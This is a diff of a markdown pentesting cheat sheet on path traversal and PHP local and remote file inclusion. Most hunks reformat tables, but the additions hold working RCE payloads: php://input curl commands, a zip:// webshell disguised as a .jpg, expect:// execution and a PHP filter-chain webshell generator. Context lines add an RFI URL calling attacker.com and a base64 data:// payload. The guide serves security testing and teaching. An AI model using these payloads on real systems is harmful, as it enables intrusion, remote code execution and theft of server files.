@@ -66,8 +66,8 @@ The sequence and separator depend on the operating system and how the path is la
 - `../` : Moves up one directory level.
 - `/etc/passwd`, `/proc/self/environ`, `/proc/self/cmdline` : Common high-value absolute targets.
 - Null byte `%00` (legacy PHP < 5.3.4, or any code using C-style string length) : Truncates the string at the server/OS level, dropping anything appended after it — e.g., a forced extension.
-    - `index%00` → server appends `.txt` internally, but the OS sees just `index` (extension is cut off by the null byte)
-    - `index.php%00` → forces the app to treat the request as `index.php`, while a `.txt` suffix the code tries to append never gets applied, so content meant to be served as text (e.g. `txtindex.php`) can be reached/rendered as if it were the raw file
+  - `index%00` → server appends `.txt` internally, but the OS sees just `index` (extension is cut off by the null byte)
+  - `index.php%00` → forces the app to treat the request as `index.php`, while a `.txt` suffix the code tries to append never gets applied, so content meant to be served as text (e.g. `txtindex.php`) can be reached/rendered as if it were the raw file
 
 ### Windows
 
@@ -81,10 +81,10 @@ When `../` or `/` are filtered or a WAF is in front of the app, encode the chara
 
 ### 5.1 Single URL Encoding
 
-|Char|Encoded|
+| Char | Encoded |
 |---|---|
-|`.`|`%2e`|
-|`/`|`%2f`|
+| `.` | `%2e` |
+| `/` | `%2f` |
 
 ```
 %2e%2e%2f  →  ../
@@ -125,13 +125,13 @@ This technique is useful when a filter specifically blocks the literal string `%
 
 ### 5.4 Other Bypass Variants
 
-|Technique|Example|Bypasses|
+| Technique | Example | Bypasses |
 |---|---|---|
-|Non-recursive strip|`....//`|Filters that remove `../` only once, not iteratively|
-|Overlong UTF-8|`%c0%ae%c0%ae%c0%af`|Legacy/unpatched Unicode decoders|
-|Backslash mix|`..\/` or `/..\..\`|Normalization logic written only for one OS style|
-|Null byte|`%00`|Legacy PHP/C string-handling truncation bugs|
-|Path parameter|`..;/`|Old servlet containers splitting on `;`|
+| Non-recursive strip | `....//` | Filters that remove `../` only once, not iteratively |
+| Overlong UTF-8 | `%c0%ae%c0%ae%c0%af` | Legacy/unpatched Unicode decoders |
+| Backslash mix | `..\/` or `/..\..\` | Normalization logic written only for one OS style |
+| Null byte | `%00` | Legacy PHP/C string-handling truncation bugs |
+| Path parameter | `..;/` | Old servlet containers splitting on `;` |
 
 ## 📍 6. Attack Surface & Discovery (Where to Look)
 
@@ -235,7 +235,7 @@ $page = $_GET['page'];
 include $page . '.php';
 ```
 
-Because `.php` is appended, terminate the attacker-controlled URL early using `?` or `#` (everything after becomes a query string / fragment on the _remote_ request, and PHP simply ignores or mishandles the appended `.php`):
+Because `.php` is appended, terminate the attacker-controlled URL early using `?` or `#` (everything after becomes a query string / fragment on the *remote* request, and PHP simply ignores or mishandles the appended `.php`):
 
 ```
 http://victim.com/?page=http://attacker.com:9191/1?
@@ -263,9 +263,33 @@ data://text/plain;base64,PD9waHAgc3lzdGVtKCdscycpOyA/Pg==
 
 (The second payload decodes to a PHP one-liner that executes `ls` — confirm RCE this way instead of blind-guessing.)
 
+**`php://input` Wrapper (RCE via POST body)**
+
+When `allow_url_include` is on, the `php://input` wrapper reads the raw POST body as the "included" file content — send the PHP payload directly in the request body instead of hosting it remotely:
+
+```bash
+curl -d "<?php echo shell_exec('id'); ?>" "http://target.com:9090/lfi.php?page=php://input"
+curl -X POST -d "<?php echo shell_exec('id'); ?>" "http://target.com:2410?page=php://input"
+```
+
+**`compress.zlib://` Wrapper**
+
+Fetches and decompresses a remote or local resource through the zlib stream filter — another way to pull in remote content when direct `http://` inclusion is filtered:
+
+```
+compress.zlib://http://target.com/r.txt
+compress.zlib:///etc/passwd
+```
+
+Compare with the plain local read for reference:
+
+```
+file:///etc/passwd
+```
+
 ### 7.6 Local File Inclusion (LFI) — PHP
 
-LFI applies when `allow_url_include = Off`, so only local files can be pulled in — RCE then depends on getting attacker-controlled _content_ onto the local disk first (or finding a wrapper that executes inline data).
+LFI applies when `allow_url_include = Off`, so only local files can be pulled in — RCE then depends on getting attacker-controlled *content* onto the local disk first (or finding a wrapper that executes inline data).
 
 **1) Log Poisoning**
 
@@ -317,6 +341,45 @@ When you just want the PHP source instead of triggering execution (useful for au
 
 Decode the base64 response to get the raw, un-executed source of `index.php`.
 
+**5) `zip://` Wrapper (Upload a Zip, Trigger via Traversal/Include)**
+
+Package the payload inside a zip archive, rename it with an allowed extension (e.g. `.jpg`) to get past upload filters, then reference the internal archive entry with `zip://archive#entry` (URL-encode `#` as `%23`):
+
+```bash
+nano payload.php
+# <?php system($_GET['cmd']); ?>
+
+zip c.zip payload.php
+mv c.zip test.jpg
+rm payload.php
+```
+
+```
+zip://test.jpg#payload.php        --> raw syntax
+```
+
+```
+http://target.com:9090/index.php?page=zip://test.jpg%23payload.php
+```
+
+**6) `expect://` Wrapper (Direct Command Execution)**
+
+If the `expect` PECL module is loaded, this wrapper executes a command directly — no need to smuggle PHP code through a file at all:
+
+```
+expect://id
+```
+
+**7) LFI → RCE via PHP Filter Chains (no upload needed)**
+
+The classic `php://filter` chain can be abused to *generate* arbitrary PHP code purely through chained filter conversions, turning a plain file-read primitive into RCE without ever writing a file to disk. The [php_filter_chain_generator](https://github.com/synacktiv/php_filter_chain_generator) tool automates building the filter chain for a given payload:
+
+```bash
+python3 php_filter_chain_generator.py --chain '<?php system($_GET[c]); ?>'
+```
+
+The tool outputs a long `php://filter/...` chain to pass as the `page` parameter value; the backend's `include()` call ends up executing the generated payload.
+
 ### 7.7 Arbitrary File Download
 
 Distinguish this from LFI/RFI: there's no `include`/`require` involved, just a download/serving endpoint that trusts user input for the file path.
@@ -335,7 +398,6 @@ Craft an archive where an entry's filename contains `../../../` so that extracti
 ### 7.9 Blind Path Traversal
 
 When there's no direct output, confirm via:
-
 - **Timing:** Point the path at a large file (`/dev/urandom` read with a size limit) to observe response delay vs a baseline.
 - **OOB:** If the parameter is passed to something that resolves network paths (rare, e.g., UNC paths on Windows `\\attacker-server\share`), listen with `responder` or SMB server for an inbound auth attempt.
 
@@ -363,6 +425,7 @@ _Note: Always capture a baseline response (normal file request, non-existent fil
 - **Zip Slip tooling:** `evilarc` for crafting malicious archives.
 - **wfuzz:** Parameter and payload fuzzing with encoding chains.
 - **exiftool / gifsicle:** Embedding payloads into image metadata for LFI-via-upload chains.
+- **php_filter_chain_generator:** Automates PHP filter-chain generation for LFI → RCE without needing a file upload ([GitHub - synacktiv](https://github.com/synacktiv/php_filter_chain_generator)).
 - **Payload Resources:** [PayloadsAllTheThings - Directory Traversal](https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Directory%20Traversal), [PHP wrappers reference](https://www.php.net/manual/en/wrappers.php)
 
 ## 🛡️ 10. Prevention & Remediation
